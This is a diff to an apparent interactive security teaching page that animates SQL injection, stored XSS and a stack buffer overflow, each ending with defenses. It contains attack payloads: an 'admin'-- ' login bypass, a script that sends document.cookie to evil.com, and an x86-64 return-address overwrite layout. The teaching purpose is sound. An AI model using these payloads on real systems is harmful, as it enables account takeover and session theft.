@@ -321,17 +321,17 @@ footer{text-align:center;padding:1.5rem;border-top:1px solid rgba(184,147,58,.08
       <div style="font-size:.55rem;letter-spacing:.16em;color:var(--dim);margin-bottom:.75rem;text-transform:uppercase">Memory Stack</div>
       <div class="memory-stack" id="bof-stack">
         <div class="mem-row" id="bof-row-ret">
-          <span class="mem-addr">0xFFFF</span>
+          <span class="mem-addr">rbp+8</span>
           <span class="mem-label">Return Address</span>
           <div class="mem-bytes" id="bof-ret-bytes"></div>
         </div>
         <div class="mem-row" id="bof-row-reg">
-          <span class="mem-addr">0xFFF8</span>
-          <span class="mem-label">Saved Registers</span>
+          <span class="mem-addr">rbp</span>
+          <span class="mem-label">Saved RBP</span>
           <div class="mem-bytes" id="bof-reg-bytes"></div>
         </div>
         <div class="mem-row target" id="bof-row-buf">
-          <span class="mem-addr">0xFFF0</span>
+          <span class="mem-addr">rbp-8</span>
           <span class="mem-label">Buffer [8 bytes]</span>
           <div class="mem-bytes" id="bof-buf-bytes"></div>
         </div>
@@ -366,32 +366,32 @@ document.querySelectorAll('a,button').forEach(el=>{
 const ATTACKS = {
   sqli: {
     steps: [
-      { what:"Normal login: user submits username and password. The query is safe and well-formed.", code:'<span class="kw">SELECT</span> * <span class="kw">FROM</span> users\n<span class="kw">WHERE</span> user=<span class="str">\'alice\'</span>\n<span class="kw">AND</span>  pass=<span class="str">\'••••\'</span>', actors:[{cls:'active',st:'Submitting login'},{cls:'active',st:'Building query'},{cls:'',st:'Awaiting query'}], arrows:[true,true], defend:null },
-      { what:"Attacker examines the login form and crafts a malicious input designed to break the SQL logic.", code:'Username: <span class="bad">\' OR \'1\'=\'1</span>\nPassword: <span class="str">anything</span>', actors:[{cls:'danger',st:'Injecting payload'},{cls:'',st:'Receiving input'},{cls:'',st:'Idle'}], arrows:[false,false], defend:null },
-      { what:"The server inserts the input directly into the SQL query without sanitization. The injected OR clause makes the condition always true.", code:'<span class="kw">SELECT</span> * <span class="kw">FROM</span> users\n<span class="kw">WHERE</span> user=<span class="str">\'\'</span> <span class="bad">OR \'1\'=\'1\'</span>\n<span class="comment">--</span> <span class="comment">\' AND pass=\'x\'</span>', actors:[{cls:'danger',st:'Payload inserted'},{cls:'danger',st:'Unsafe query built'},{cls:'',st:'Idle'}], arrows:[false,false], defend:null },
-      { what:"The malicious query is sent to the database. The injected logic bypasses the password check entirely.", code:'<span class="comment">// Sending to DB...</span>\n<span class="bad">OR \'1\'=\'1\'</span> <span class="comment">→ always TRUE</span>\n<span class="comment">-- comment drops password check</span>', actors:[{cls:'danger',st:'Query sent'},{cls:'danger',st:'Forwarding'},{cls:'danger',st:'Receiving'}], arrows:['danger','danger'], defend:null },
-      { what:"The database evaluates the always-true condition and returns ALL rows from the users table — every account.", code:'<span class="comment">// DB returns all rows</span>\n<span class="ok">user: admin  | role: superuser</span>\n<span class="ok">user: alice  | role: user</span>\n<span class="ok">user: bob    | role: user</span>', actors:[{cls:'danger',st:'Authenticated!'},{cls:'danger',st:'All users returned'},{cls:'success',st:'Leaked all rows'}], arrows:[false,false], defend:null },
-      { what:"Authentication is bypassed. The attacker is logged in as the first user (usually admin). Full account takeover achieved.", code:'<span class="bad">// RESULT: Admin access granted</span>\n<span class="ok">session_token = "eyJhbGci..."</span>\n<span class="bad">role = "superuser"</span>', actors:[{cls:'success',st:'ADMIN ACCESS'},{cls:'success',st:'Session created'},{cls:'success',st:'Data exposed'}], arrows:[false,false], granted:true, defend:"🛡 Defense: Use parameterized queries / prepared statements. NEVER interpolate user input into SQL. Apply input validation and principle of least privilege on DB accounts." }
+      { what:"Normal login: user submits username and password. The server concatenates them into the query string, which works only as long as the input contains no quotes.", code:'<span class="kw">SELECT</span> * <span class="kw">FROM</span> users\n<span class="kw">WHERE</span> username=<span class="str">\'alice\'</span> <span class="kw">AND</span> password=<span class="str">\'••••\'</span>', actors:[{cls:'active',st:'Submitting login'},{cls:'active',st:'Building query'},{cls:'',st:'Awaiting query'}], arrows:[true,true], defend:null },
+      { what:"Attacker crafts a username that closes the string literal early and starts an SQL comment. Note the trailing space after -- (MySQL requires it).", code:'Username: <span class="bad">admin\'-- </span><span class="comment">(trailing space)</span>\nPassword: <span class="str">anything</span>', actors:[{cls:'danger',st:'Injecting payload'},{cls:'',st:'Receiving input'},{cls:'',st:'Idle'}], arrows:[false,false], defend:null },
+      { what:"The server pastes the input into the SQL string unchanged. The quote in the payload ends the username literal and -- turns the rest of the line, including the password check, into a comment.", code:'<span class="kw">SELECT</span> * <span class="kw">FROM</span> users\n<span class="kw">WHERE</span> username=<span class="str">\'</span><span class="bad">admin\'-- </span><span class="comment">\' AND password=\'anything\'</span>', actors:[{cls:'danger',st:'Payload inserted'},{cls:'danger',st:'Unsafe query built'},{cls:'',st:'Idle'}], arrows:[false,false], defend:null },
+      { what:"The query reaches the database. Everything after -- is ignored, so the only condition left is the username. The password is never checked.", code:'<span class="comment">// What the DB actually evaluates:</span>\n<span class="kw">WHERE</span> username=<span class="str">\'admin\'</span>\n<span class="comment">-- \' AND password=\'anything\'   ← ignored</span>', actors:[{cls:'danger',st:'Query sent'},{cls:'danger',st:'Forwarding'},{cls:'danger',st:'Receiving'}], arrows:['danger','danger'], defend:null },
+      { what:"The database finds the row where username = 'admin' and returns it, exactly as if the correct password had been supplied.", code:'<span class="comment">// DB returns the matching row</span>\n<span class="ok">id: 1 | user: admin | role: superuser</span>', actors:[{cls:'danger',st:'Authenticated!'},{cls:'danger',st:'Admin row returned'},{cls:'success',st:'Returned admin row'}], arrows:[false,false], defend:null },
+      { what:"Authentication is bypassed. The attacker is logged in as admin without knowing the password. Full account takeover achieved.", code:'<span class="bad">// RESULT: Admin access granted</span>\n<span class="ok">session_token = "eyJhbGci..."</span>\n<span class="bad">role = "superuser"</span>', actors:[{cls:'success',st:'ADMIN ACCESS'},{cls:'success',st:'Session created'},{cls:'success',st:'Data exposed'}], arrows:[false,false], granted:true, defend:"🛡 Defense: Use parameterized queries / prepared statements (WHERE username = ? AND password_hash = ?). The input admin'--  is then just a username string that matches no user. NEVER concatenate user input into SQL. Also store password hashes, not passwords, and give the DB account least privilege." }
     ]
   },
   xss: {
     steps: [
-      { what:"Attacker discovers a comment or input field on a website that displays user-supplied content without sanitization.", code:'<span class="comment">// Vulnerable comment box found</span>\n<span class="kw">&lt;input</span> <span class="str">name="comment"</span> <span class="kw">/&gt;</span>\n<span class="comment">// No sanitization detected</span>', actors:[{cls:'active',st:'Scanning site'},{cls:'active',st:'Comment enabled'},{cls:'',st:'Using site'}], arrows:[false,false], defend:null },
-      { what:"The attacker submits a script tag as their comment. The website stores it in the database without stripping HTML.", code:'<span class="kw">&lt;script&gt;</span>\n  fetch(<span class="str">\'https://evil.com?c=\'</span>\n    + <span class="bad">document.cookie</span>);\n<span class="kw">&lt;/script&gt;</span>', actors:[{cls:'danger',st:'Submitting payload'},{cls:'danger',st:'Storing script'},{cls:'',st:'Unaware'}], arrows:['danger',false], defend:null },
-      { what:"The server stores the raw script tag in its database without sanitization. A ✗ where there should be an encoding step.", code:'<span class="comment">// DB stores raw HTML — no encoding</span>\n<span class="bad">INSERT INTO comments VALUES (</span>\n  <span class="bad">\'&lt;script&gt;fetch(evil...)&lt;/script&gt;\'</span>\n<span class="bad">)</span>', actors:[{cls:'',st:'Idle'},{cls:'danger',st:'Script stored ✗'},{cls:'',st:'Unaware'}], arrows:[false,false], defend:null },
-      { what:"An innocent victim loads the page. Their browser requests the page and receives the HTML — including the stored script.", code:'<span class="comment">// Victim requests page</span>\n<span class="kw">GET</span> /comments <span class="str">HTTP/1.1</span>\n<span class="comment">// Response includes stored script</span>', actors:[{cls:'',st:'Idle'},{cls:'active',st:'Serving page'},{cls:'active',st:'Loading page'}], arrows:[false,'danger'], defend:null },
+      { what:"Attacker discovers a comment field on a website that displays user-supplied content without encoding it on output.", code:'<span class="comment">// Vulnerable comment box found</span>\n<span class="kw">&lt;input</span> <span class="str">name="comment"</span> <span class="kw">/&gt;</span>\n<span class="comment">// Comments are rendered as raw HTML</span>', actors:[{cls:'active',st:'Scanning site'},{cls:'active',st:'Comment enabled'},{cls:'',st:'Using site'}], arrows:[false,false], defend:null },
+      { what:"The attacker submits a script tag as their comment. The website saves it to the database like any other comment.", code:'<span class="kw">&lt;script&gt;</span>\n  fetch(<span class="str">\'https://evil.com?c=\'</span>\n    + <span class="bad">document.cookie</span>);\n<span class="kw">&lt;/script&gt;</span>', actors:[{cls:'danger',st:'Submitting payload'},{cls:'danger',st:'Storing script'},{cls:'',st:'Unaware'}], arrows:['danger',false], defend:null },
+      { what:"The server stores the comment text as-is (via a parameterized INSERT). Storing raw text is fine: data should be encoded when it is output, for the context it is output into, not when it is saved.", code:'<span class="comment">// DB stores the text unchanged (this part is OK)</span>\n<span class="kw">INSERT INTO</span> comments (body) <span class="kw">VALUES</span> (?)\n  <span class="str">\'&lt;script&gt;fetch(evil...)&lt;/script&gt;\'</span>', actors:[{cls:'',st:'Idle'},{cls:'active',st:'Comment stored'},{cls:'',st:'Unaware'}], arrows:[false,false], defend:null },
+      { what:"An innocent victim loads the page. The server inserts the stored comment into the HTML without output encoding. This is the bug (✗): the text should have been HTML-encoded here, at render time.", code:'<span class="kw">GET</span> /comments <span class="str">HTTP/1.1</span>\n<span class="bad">html += \'&lt;p&gt;\' + comment.body + \'&lt;/p&gt;\'  // ✗ no encoding</span>\n<span class="comment">// fix: escapeHtml(comment.body) or el.textContent = body</span>', actors:[{cls:'',st:'Idle'},{cls:'active',st:'Serving page'},{cls:'active',st:'Loading page'}], arrows:[false,'danger'], defend:null },
       { what:"The victim's browser executes the injected script as if it were part of the site — because it came from the trusted domain.", code:'<span class="bad">// Runs in victim browser context</span>\n<span class="kw">document</span>.cookie\n<span class="bad">→ "session=abc123; user=victim"</span>', actors:[{cls:'',st:'Waiting'},{cls:'',st:'Script delivered'},{cls:'danger',st:'Script executing!'}], arrows:[false,false], defend:null },
-      { what:"The victim's session cookie is sent to the attacker's server. The attacker can now impersonate the victim with no password needed.", code:'<span class="bad">// Cookie exfiltrated</span>\n<span class="kw">GET</span> evil.com<span class="bad">?c=session=abc123</span>\n<span class="ok">// Attacker replays session token</span>', actors:[{cls:'success',st:'Cookie received!'},{cls:'success',st:'Delivered payload'},{cls:'success',st:'Session stolen'}], arrows:[false,false], granted:true, defend:"🛡 Defense: Escape/encode all user-supplied output (use textContent not innerHTML). Set HttpOnly on cookies so JS can't read them. Implement a strict Content Security Policy (CSP)." }
+      { what:"The victim's session cookie is sent to the attacker's server. The attacker can now impersonate the victim with no password needed.", code:'<span class="bad">// Cookie exfiltrated</span>\n<span class="kw">GET</span> evil.com<span class="bad">?c=session=abc123</span>\n<span class="ok">// Attacker replays session token</span>', actors:[{cls:'success',st:'Cookie received!'},{cls:'success',st:'Delivered payload'},{cls:'success',st:'Session stolen'}], arrows:[false,false], granted:true, defend:"🛡 Defense: Encode all user-supplied data at output time for its context (use textContent, not innerHTML). Set HttpOnly on cookies so JS can't read them. Implement a strict Content Security Policy (CSP)." }
     ]
   },
   bof: {
     steps: [
-      { what:"Normal program execution: a function allocates an 8-byte buffer on the stack to store user input. Return address is safe.", mem:{buf:0, reg:0, ret:'safe'}, defend:null },
-      { what:"Safe input: user sends 5 bytes. The buffer holds them easily. Stack is clean — no overflow.", mem:{buf:5, reg:0, ret:'safe'}, defend:null },
-      { what:"Attacker sends 20 bytes — far exceeding the 8-byte buffer limit. The program doesn't check input length.", mem:{buf:8, reg:0, ret:'safe', incoming:true}, defend:null },
-      { what:"The buffer fills and bytes start corrupting the saved registers region — memory adjacent to the buffer.", mem:{buf:8, reg:4, ret:'safe'}, defend:null },
-      { what:"Overflow continues. The return address is overwritten with an attacker-controlled value pointing to malicious shellcode.", mem:{buf:8, reg:6, ret:'corrupt'}, defend:null },
-      { what:"When the function returns, execution jumps to the attacker's shellcode. Arbitrary code runs with the process's privileges — often root.", mem:{buf:8, reg:6, ret:'shell'}, shell:true, defend:"🛡 Defense: Use memory-safe languages (Rust, Go). Enable stack canaries, ASLR, and NX/DEP. Always validate input length. Use bounds-checking functions (strncpy, not strcpy)." }
+      { what:"Normal execution on x86-64: vuln() has char buf[8] and reads input with gets(buf). Above the buffer sit the saved RBP (8 bytes) and the return address (8 bytes, little-endian 0x401186) that ret will jump back to.", mem:{buf:0, reg:0, ret:'safe'}, defend:null },
+      { what:"Safe input: user sends 5 bytes. The buffer holds them easily. Saved RBP and the return address are untouched.", mem:{buf:5, reg:0, ret:'safe'}, defend:null },
+      { what:"Attacker sends 24 bytes: 16 bytes of 'A' (0x41) padding followed by an 8-byte address. gets() never checks the destination size (and, unlike strcpy, happily copies the 00 bytes in the address), so it keeps writing past the 8-byte buffer.", mem:{buf:8, reg:0, ret:'safe', incoming:true}, defend:null },
+      { what:"The buffer fills and the next 8 bytes overwrite the saved RBP. With a stack canary (-fstack-protector-strong) a random value sits here first; it would be overwritten and the program would abort before returning.", mem:{buf:8, reg:8, ret:'safe'}, defend:null },
+      { what:"The last 8 bytes overwrite the return address with 0x4011d6, stored little-endian as d6 11 40 00 00 00 00 00. This demo binary has no canary and no PIE, so the address is fixed and known.", mem:{buf:8, reg:8, ret:'corrupt'}, defend:null },
+      { what:"On ret, RIP becomes 0x4011d6: code the attacker chose. NX/DEP stops classic shellcode placed on the stack, so real exploits jump to existing code instead (ret2libc, or a ROP chain of gadgets), and with ASLR they first need an address leak. Here it reaches a function that spawns a shell, running with the process's privileges (root only if the binary is setuid-root).", mem:{buf:8, reg:8, ret:'shell'}, shell:true, defend:"🛡 Defense: Prefer memory-safe languages (Rust, Go, Java, C#). In C, use bounds-checked APIs: fgets(buf, sizeof buf, stdin), snprintf(buf, sizeof buf, ...), strlcpy; never gets/strcpy/sprintf. Keep mitigations on: stack canaries, NX/DEP, ASLR with PIE, _FORTIFY_SOURCE, and CET shadow stacks / CFI against ROP." }
     ]
   }
 };
@@ -417,7 +417,7 @@ const state = {
     ['buf','reg','ret'].forEach(r=>{
       const cont = document.getElementById('bof-'+r+'-bytes');
       if(!cont) return;
-      const n = r==='buf'?8:r==='reg'?6:4;
+      const n = 8;
       for(let i=0;i<n;i++){
         const b=document.createElement('div');
         b.className='mem-byte';
@@ -496,24 +496,26 @@ function renderBof(s, animate){
     if(i < m.buf){ b.classList.add('filled'); b.textContent='41'; }
     else { b.textContent='00'; }
   }
-  // reg bytes
-  for(let i=0;i<6;i++){
+  // saved RBP (x86-64, little-endian): caller's frame pointer 0x7fffffffe450
+  const RBP=['50','e4','ff','ff','ff','7f','00','00'];
+  for(let i=0;i<8;i++){
     const b = document.getElementById('bof-reg-b'+i);
     if(!b) continue;
     b.className='mem-byte';
-    if(i < m.reg){ b.classList.add(m.buf>=8?'overflow':'filled'); b.textContent=m.buf>=8?'41':'00'; }
-    else { b.textContent='00'; }
+    if(i < m.reg){ b.classList.add('overflow'); b.textContent='41'; }
+    else { b.textContent=RBP[i]; }
   }
-  // ret address
+  // return address (little-endian): 0x401186 back into the caller, or the attacker's 0x4011d6
+  const RET_OK=['86','11','40','00','00','00','00','00'];
+  const RET_EVIL=['d6','11','40','00','00','00','00','00'];
   const retRow = document.getElementById('bof-row-ret');
   retRow.className='mem-row';
-  for(let i=0;i<4;i++){
+  for(let i=0;i<8;i++){
     const b = document.getElementById('bof-ret-b'+i);
     if(!b) continue;
     b.className='mem-byte';
-    if(m.ret==='safe'){ b.textContent='c3'; }
-    else if(m.ret==='corrupt'){ b.classList.add('overflow'); b.textContent=i<2?'DE':i<3?'AD':'BE'; retRow.classList.add('corrupt'); }
-    else if(m.ret==='shell'){ b.classList.add('overflow'); b.textContent=i===0?'EF':i===1?'BE':i===2?'AD':'DE'; retRow.classList.add('corrupt'); }
+    if(m.ret==='safe'){ b.textContent=RET_OK[i]; }
+    else { b.classList.add('overflow'); b.textContent=RET_EVIL[i]; retRow.classList.add('corrupt'); }
   }
   // shell
   const sh = document.getElementById('bof-shell');
